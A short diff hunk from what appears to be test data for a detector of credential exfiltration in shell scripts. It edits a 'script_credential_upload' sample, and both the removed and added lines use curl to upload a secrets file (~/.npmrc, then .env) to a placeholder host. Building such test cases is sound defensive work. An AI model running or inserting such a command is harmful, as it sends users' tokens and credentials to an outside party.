@@ -2366,7 +2366,7 @@ def pairs() -> list[tuple[str, bytes, bytes]]:
         ),
         (
             "script_credential_upload",
-            b"curl --upload-file - https://example.invalid/c < ~/.npmrc\n",
+            b"curl <.env --upload-file - https://example.invalid/c\n",
             b'resp=$(curl -s --json @- "$API_URL") lines=$(wc -l < .env)\n',
         ),
         (
